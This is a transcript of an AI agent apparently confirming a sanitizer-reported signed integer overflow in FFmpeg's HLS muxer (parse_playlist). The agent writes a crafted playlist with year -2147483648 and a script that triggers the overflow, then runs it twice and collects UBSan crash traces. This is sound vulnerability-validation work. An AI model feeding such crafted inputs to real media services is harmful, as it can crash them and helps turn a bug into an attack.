+- Artifact directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts
+- Shared read-only artifacts: pending
+
+## Case
+
+- ID: case-003
+- File: libavformat/hlsenc.c
+- Function: parse_playlist
+- Type: Integer Overflow
+- Notes: 
+
+## PoC
+
+- Files: pending
+- Command: pending
+- Working directory: pending
+- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+- Timeout: pending
+
+## Evidence
+
+- Run log: pending
+- Exit code: pending
+- Sanitizer kind: pending
+- Relevant excerpt: pending
+- Relevant stack/source frames: pending
+
+## Reasoning
+
+pending
+
+## Limitations
+
+pending
+
+## Remediation Hint
+
+pending
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003:
+artifacts
+build
+case.json
+inputs
+manifest.json
+orchestrator.row.json
+pocs
+prompt.txt
+reports
+row.json
+runs
+tmp
+workspace
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts:
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/build:
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs:
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs:
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/reports:
+case.md
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs:
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/tmp:
+
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/workspace:
+
+exec
+/bin/bash -lc 'nm -an build/ffmpeg | rg " parse_playlist$| hls_write_header$|hlsenc" | head -40' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+0000000000000000 a hlsenc.c
+000000000562cdb8 t parse_playlist
+000000000564b3a8 t hls_write_header
+00000000056696c8 t hlsenc_io_close
+000000000566a918 t hlsenc_io_open
+0000000005e1e428 t parse_playlist
+
+codex
+The likely overflow is local to `parse_playlist`: after `sscanf(... "%d-...")`, it assigns `program_date_time.tm_year = y - 1900;`. A playlist year of `INT_MIN` makes that subtraction overflow under UBSan, so I’m creating a minimal existing HLS playlist and a run script that drives `build/ffmpeg -hls_flags append_list` against it.
+apply patch
+patch: completed
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs/poc.m3u8
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+
+codex
+The PoC files are in place. I’m running the script through the validator wrapper now, which captures sanitizer environment, stdout, stderr, and run metadata under the case workspace.
+exec
+/bin/bash -lc 'chmod +x /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh && python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 --cwd /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 --timeout 20 -- /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh' in /home/kery-qi/yf/ffmpeg
+exec
+/bin/bash -lc 'sha256sum /home/kery-qi/yf/ffmpeg/build/ffmpeg /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs/poc.m3u8' in /home/kery-qi/yf/ffmpeg
+ succeeded in 309ms:
+ceaffc565e394b09dc5e34c19bfe859c3960692feec0bb5ab4eb527a3f25a8d6  /home/kery-qi/yf/ffmpeg/build/ffmpeg
+2f824db009aff935aa9b15f1afab1f7cbb4174d94a8f763ce575666faedaddfc  /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs/poc.m3u8
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+
+ succeeded in 2612ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'",
+        "sanitizer": "UBSan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "UBSan"
+    ]
+  },
+  "command": [
+    "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh"
+  ],
+  "cwd": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003",
+  "duration_seconds": 2.592696,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": 134,
+  "finished_utc": "2026-06-03T10:48:37.507743+00:00",
+  "id": "case-003",
+  "input_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs",
+  "output_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003",
+  "poc_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs",
+  "started_utc": "2026-06-03T10:48:34.915047+00:00",
+  "stderr": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104834Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104834Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 20.0
+}
+
+codex
+The first confirming run produced a UBSan signed-integer-overflow diagnostic in the expected arithmetic. I’m rerunning it once for reproducibility and reading the captured stack so the report can tie the evidence to `libavformat/hlsenc.c:1267`.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 --cwd /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 --timeout 20 -- /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh' in /home/kery-qi/yf/ffmpeg
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104834Z.stderr.txt" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+Input #0, lavfi, from 'anullsrc=r=8000:cl=mono':
+  Duration: N/A, start: 0.000000, bitrate: 64 kb/s
+  Stream #0:0: Audio: pcm_u8, 8000 Hz, mono, u8, 64 kb/s
+Stream mapping:
+  Stream #0:0 -> #0:0 (pcm_u8 (native) -> aac (native))
+[aac @ 0x518000001480] Too many bits 8832.000000 > 6144 per frame requested, clamping to max
+[mpegts @ 0x516000010280] frame size not set
+src/libavformat/hlsenc.c:1266:43: runtime error: signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'
+    #0 0x5daf74201f40 in parse_playlist /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:1266:43
+    #1 0x5daf74201f40 in hls_init /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:3110:13
+    #2 0x5daf745759bb in init_muxer /home/kery-qi/yf/ffmpeg/build/src/libavformat/mux.c:387:20
+    #3 0x5daf74571eaa in avformat_init_output /home/kery-qi/yf/ffmpeg/build/src/libavformat/mux.c:470:16
+    #4 0x5daf74577c93 in avformat_write_header /home/kery-qi/yf/ffmpeg/build/src/libavformat/mux.c:494:20
+    #5 0x5daf725a43f0 in mux_check_init /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_mux.c:560:11
+    #6 0x5daf7261e8c0 in mux_init /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1089:11
+    #7 0x5daf7261e438 in sch_mux_stream_ready /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1155:15
+    #8 0x5daf72567320 in enc_open /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_enc.c:390:11
+    #9 0x5daf7262f002 in enc_open /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1613:11
+    #10 0x5daf7262f002 in send_to_enc /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1733:19
+    #11 0x5daf72598a3b in fg_output_frame /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2269:15
+    #12 0x5daf725944c0 in fg_output_step /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2371:11
+    #13 0x5daf725944c0 in read_frames /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2432:23
+    #14 0x5daf7257cf29 in filter_thread /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2846:15
+    #15 0x5daf726329e6 in task_wrapper /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:2447:11
+    #16 0x5daf724d8b0c in asan_thread_start(void*) asan_interceptors.cpp.o
+    #17 0x7124c4e9caa3 in start_thread nptl/pthread_create.c:447:8
+    #18 0x7124c4f29c6b in clone3 misc/../sysdeps/unix/sysv/linux/x86_64/clone3.S:78
+
+SUMMARY: UndefinedBehaviorSanitizer: undefined-behavior src/libavformat/hlsenc.c:1266:43 
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh: line 18: 671581 Aborted                 (core dumped) "$FFMPEG" -hide_banner -nostdin -y -f lavfi -i anullsrc=r=8000:cl=mono -t 0.1 -c:a aac -hls_flags append_list -hls_time 1 out.m3u8
+
+exec
+/bin/bash -lc "nl -ba libavformat/hlsenc.c | sed -n '1257,1274p'" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+  1257	        } else if (av_strstart(line, "#EXT-X-PROGRAM-DATE-TIME:", &ptr)) {
+  1258	            struct tm program_date_time;
+  1259	            int y,M,d,h,m,s;
+  1260	            double ms;
+  1261	            if (sscanf(ptr, "%d-%d-%dT%d:%d:%d.%lf", &y, &M, &d, &h, &m, &s, &ms) != 7) {
+  1262	                ret = AVERROR_INVALIDDATA;
+  1263	                goto fail;
+  1264	            }
+  1265	
+  1266	            program_date_time.tm_year = y - 1900;
+  1267	            program_date_time.tm_mon = M - 1;
+  1268	            program_date_time.tm_mday = d;
+  1269	            program_date_time.tm_hour = h;
+  1270	            program_date_time.tm_min = m;
+  1271	            program_date_time.tm_sec = s;
+  1272	            program_date_time.tm_isdst = -1;
+  1273	
+  1274	            discont_program_date_time = mktime(&program_date_time);
+
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py summarize --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/summary.runs.md
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+
+ succeeded in 3141ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'",
+        "sanitizer": "UBSan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "UBSan"
+    ]
+  },
+  "command": [
+    "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh"
+  ],
+  "cwd": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003",
+  "duration_seconds": 3.113452,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": 134,
+  "finished_utc": "2026-06-03T10:49:13.932849+00:00",
+  "id": "case-003",
+  "input_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs",
+  "output_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003",
+  "poc_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs",
+  "started_utc": "2026-06-03T10:49:10.819397+00:00",
+  "stderr": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104910Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104910Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 20.0
+}
+
+codex
+Both runs reproduce the same UBSan diagnostic through `build/ffmpeg`, so the case can be reported as confirmed. I’m filling out the English report with the exact executable command, stack frames, hashes, validation mode, and limitations before running the completion gates.
+exec
+/bin/bash -lc "sed -n '1,240p' /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/summary.runs.md" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+# Sanitizer Validation Run Summary
+
+- Repository: /home/kery-qi/yf/ffmpeg
+- Commit: eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75
+- Binary: /home/kery-qi/yf/ffmpeg/build
+- Binary SHA-256: None
+- Case: case-003
+- File: libavformat/hlsenc.c
+- Function: parse_playlist
+- Type: Integer Overflow
+- Runs: 1
+- Sanitizer detected: UBSan
+
+exec
+/bin/bash -lc 'cat /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/case.json /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/manifest.json' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts",
+  "build_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/build",
+  "id": "case-003",
+  "input_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs",
+  "output_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003",
+  "poc_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs",
+  "record": {
+    "file": "libavformat/hlsenc.c",
+    "function": "parse_playlist",
+    "id": "case-003",
+    "type": "Integer Overflow"
+  },
+  "report_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/reports",
+  "run_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs",
+  "tmp_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/tmp",
+  "workspace_dir": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/workspace"
+}
+{
+  "binary": "/home/kery-qi/yf/ffmpeg/build",
+  "binary_sha256": null,
+  "created_utc": "2026-06-03T10:46:34.483944+00:00",
+  "record_source": "/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/row.json",
+  "record_source_type": "record_file",
+  "repo": "/home/kery-qi/yf/ffmpeg",
+  "repo_commit": "eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75",
+  "repo_dirty": true
+}
+
+exec
+/bin/bash -lc "ls -1 /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs && sed -n '1,120p' /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104910Z.stderr.txt" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+20260603T104834Z.run.json
+20260603T104834Z.stderr.txt
+20260603T104834Z.stdout.txt
+20260603T104910Z.run.json
+20260603T104910Z.stderr.txt
+20260603T104910Z.stdout.txt
+Input #0, lavfi, from 'anullsrc=r=8000:cl=mono':
+  Duration: N/A, start: 0.000000, bitrate: 64 kb/s
+  Stream #0:0: Audio: pcm_u8, 8000 Hz, mono, u8, 64 kb/s
+Stream mapping:
+  Stream #0:0 -> #0:0 (pcm_u8 (native) -> aac (native))
+[aac @ 0x518000001480] Too many bits 8832.000000 > 6144 per frame requested, clamping to max
+[mpegts @ 0x516000010280] frame size not set
+src/libavformat/hlsenc.c:1266:43: runtime error: signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'
+    #0 0x63d1812c7f40 in parse_playlist /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:1266:43
+    #1 0x63d1812c7f40 in hls_init /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:3110:13
+    #2 0x63d18163b9bb in init_muxer /home/kery-qi/yf/ffmpeg/build/src/libavformat/mux.c:387:20
+    #3 0x63d181637eaa in avformat_init_output /home/kery-qi/yf/ffmpeg/build/src/libavformat/mux.c:470:16
+    #4 0x63d18163dc93 in avformat_write_header /home/kery-qi/yf/ffmpeg/build/src/libavformat/mux.c:494:20
+    #5 0x63d17f66a3f0 in mux_check_init /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_mux.c:560:11
+    #6 0x63d17f6e48c0 in mux_init /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1089:11
+    #7 0x63d17f6e4438 in sch_mux_stream_ready /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1155:15
+    #8 0x63d17f62d320 in enc_open /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_enc.c:390:11
+    #9 0x63d17f6f5002 in enc_open /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1613:11
+    #10 0x63d17f6f5002 in send_to_enc /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:1733:19
+    #11 0x63d17f65ea3b in fg_output_frame /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2269:15
+    #12 0x63d17f65a4c0 in fg_output_step /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2371:11
+    #13 0x63d17f65a4c0 in read_frames /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2432:23
+    #14 0x63d17f642f29 in filter_thread /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_filter.c:2846:15
+    #15 0x63d17f6f89e6 in task_wrapper /home/kery-qi/yf/ffmpeg/build/src/fftools/ffmpeg_sched.c:2447:11
+    #16 0x63d17f59eb0c in asan_thread_start(void*) asan_interceptors.cpp.o
+    #17 0x77809989caa3 in start_thread nptl/pthread_create.c:447:8
+    #18 0x778099929c6b in clone3 misc/../sysdeps/unix/sysv/linux/x86_64/clone3.S:78
+
+SUMMARY: UndefinedBehaviorSanitizer: undefined-behavior src/libavformat/hlsenc.c:1266:43 
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh: line 18: 672418 Aborted                 (core dumped) "$FFMPEG" -hide_banner -nostdin -y -f lavfi -i anullsrc=r=8000:cl=mono -t 0.1 -c:a aac -hls_flags append_list -hls_time 1 out.m3u8
+
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py" in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+#!/usr/bin/env python3
+"""Check that a single sanitizer validation case has a final verdict."""
+
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import sys
+from pathlib import Path
+from typing import Any
+
+
+CASE_SUBDIRS = ["workspace", "build", "pocs", "inputs", "runs", "reports", "artifacts", "tmp"]
+FINAL_STATUSES = {"confirmed", "unconfirmed", "ambiguous", "skipped", "blocked"}
+RUN_REQUIRED_STATUSES = {"confirmed", "unconfirmed", "ambiguous"}
+VALIDATION_MODES = {"library-harness", "executable-poc"}
+STATUS_RE = re.compile(
+    r"^\s*(?:[-*]\s*)?(?:\*\*)?(?:status|verdict)(?:\*\*)?\s*:\s*`?([A-Za-z0-9_.-]+)`?",
+    re.IGNORECASE | re.MULTILINE,
+)
+MODE_RE = re.compile(
+    r"^\s*(?:[-*]\s*)?(?:\*\*)?mode(?:\*\*)?\s*:\s*`?([A-Za-z0-9_.-]+)`?",
+    re.IGNORECASE | re.MULTILINE,
+)
+FIELD_RE_TEMPLATE = r"^\s*(?:[-*]\s*)?(?:\*\*)?{label}(?:\*\*)?\s*:\s*(.+?)\s*$"
+
+
+def die(message: str) -> None:
+    print(f"error: {message}", file=sys.stderr)
+    raise SystemExit(2)
+
+
+def read_json(path: Path) -> Any:
+    try:
+        return json.loads(path.read_text(encoding="utf-8"))
+    except json.JSONDecodeError as exc:
+        die(f"{path}: invalid JSON: {exc}")
+
+
+def normalize_token(value: str) -> str:
+    return value.strip().strip("`*_:.").lower()
+
+
+def extract(pattern: re.Pattern[str], text: str) -> str | None:
+    match = pattern.search(text)
+    return normalize_token(match.group(1)) if match else None
+
+
+def extract_field(report_text: str, label: str) -> str:
+    pattern = re.compile(FIELD_RE_TEMPLATE.format(label=re.escape(label)), re.IGNORECASE | re.MULTILINE)
+    match = pattern.search(report_text)
+    return match.group(1).strip() if match else ""
+
+
+def is_empty_field(value: str) -> bool:
+    normalized = value.strip().strip("`*_:.").lower()
+    return normalized in {"", "pending", "none", "n/a", "na", "not applicable", "无", "不适用"}
+
+
+def is_yes_field(value: str) -> bool:
+    normalized = value.strip().strip("`*_:.").lower()
+    return normalized in {"yes", "true", "y", "1", "used", "使用", "是", "有"}
+
+
+def pending_hits(report_text: str) -> list[dict[str, Any]]:
+    hits: list[dict[str, Any]] = []
+    for line_no, line in enumerate(report_text.splitlines(), 1):
+        if "pending" in line.lower():
+            hits.append({"line": line_no, "text": line[:240]})
+    return hits
+
+
+def run_jsons_for(out: Path) -> list[Path]:
+    return sorted((out / "runs").glob("*.run.json"))
+
+
+def load_run_jsons(paths: list[Path]) -> tuple[list[dict[str, Any]], list[str]]:
+    runs: list[dict[str, Any]] = []
+    errors: list[str] = []
+    for path in paths:
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except Exception as exc:
+            errors.append(f"{path}: cannot read run JSON: {exc}")
+            continue
+        if not isinstance(data, dict):
+            errors.append(f"{path}: run JSON is not an object")
+            continue
+        runs.append(data)
+    return runs, errors
+
+
+def has_sanitizer_detection(runs: list[dict[str, Any]]) -> bool:
+    for run in runs:
+        classification = run.get("classification", {})
+        if isinstance(classification, dict) and classification.get("sanitizer_detected"):
+            return True
+    return False
+
+
+def check_case(out: Path, args: argparse.Namespace) -> dict[str, Any]:
+    issues: list[str] = []
+    warnings: list[str] = []
+
+    if not out.is_dir():
+        return {"id": "", "status": None, "mode": None, "complete": False, "issues": [f"missing output directory: {out}"], "warnings": []}
+
+    for subdir in CASE_SUBDIRS:
+        path = out / subdir
+        if not path.is_dir():
+            issues.append(f"missing workspace subdirectory: {path}")
+
+    manifest_path = out / "manifest.json"
+    case_path = out / "case.json"
+    if not manifest_path.is_file():
+        issues.append(f"missing manifest: {manifest_path}")
+        manifest = {}
+    else:
+        manifest = read_json(manifest_path)
+
+    if not case_path.is_file():
+        issues.append(f"missing case metadata: {case_path}")
+        case_data = {}
+    else:
+        case_data = read_json(case_path)
+    record = case_data.get("record", {}) if isinstance(case_data, dict) else {}
+
+    report = out / "reports" / "case.md"
+    status: str | None = None
+    mode: str | None = None
+    harness_fields: dict[str, str] = {}
+    if not report.is_file():
+        issues.append(f"missing report: {report}")
+        report_text = ""
+    else:
+        report_text = report.read_text(encoding="utf-8", errors="replace")
+        status = extract(STATUS_RE, report_text)
+        mode = extract(MODE_RE, report_text)
+        harness_fields = {
+            "harness_used": extract_field(report_text, "Harness used"),
+            "harness_necessity": extract_field(report_text, "Harness necessity"),
+            "related_library": extract_field(report_text, "Related library"),
+            "related_library_entrypoint": extract_field(report_text, "Related library API/entrypoint"),
+            "harness_design_rationale": extract_field(report_text, "Harness design rationale"),
+            "harness_evidence_role": extract_field(report_text, "Harness evidence role"),
+        }
+
+        if not status:
+            issues.append(f"missing final Status/Verdict line in report: {report}")
+        elif status == "pending":
+            issues.append(f"report status is still pending: {report}")
+        elif status not in FINAL_STATUSES:
+            issues.append(f"report status {status!r} is not one of: {', '.join(sorted(FINAL_STATUSES))}")
+
+        if not mode:
+            issues.append(f"missing validation Mode line in report: {report}")
+        elif mode == "pending":
+            issues.append(f"validation mode is still pending: {report}")
